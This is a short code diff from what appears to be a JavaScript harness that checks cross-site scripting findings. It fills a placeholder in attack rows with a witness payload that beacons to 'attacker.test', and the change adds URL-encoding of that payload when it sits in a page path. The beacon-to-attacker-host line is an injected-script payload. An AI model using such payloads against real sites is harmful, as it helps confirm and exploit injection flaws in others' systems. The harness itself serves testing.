@@ -20,7 +20,12 @@ const rows = stated.rows.filter((r) => !only.length || only.includes(r.id));
 if (only.length && rows.length !== new Set(only).size) throw new Error(`an unknown row among: ${only}`);
 
 // The witness names its row, so a late one is never another row's. It asks the attacker's server, since the page may have no opener.
-const filled = (value, id) => JSON.parse(JSON.stringify(value).replaceAll('W', `navigator.sendBeacon('http://attacker.test/fired-${id}')`));
+// In a path it is escaped, since its slashes would part it.
+const filled = (value, id) => {
+  const witness = `navigator.sendBeacon('http://attacker.test/fired-${id}')`;
+  const inPath = (step) => step.open ? { ...step, open: step.open.replace(/^[^?#]*/, (path) => path.replaceAll('W', encodeURIComponent(witness))) } : step;
+  return JSON.parse(JSON.stringify(value.map(inPath)).replaceAll('W', witness));
+};
 
 async function attacker(rows, wait) {
   const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
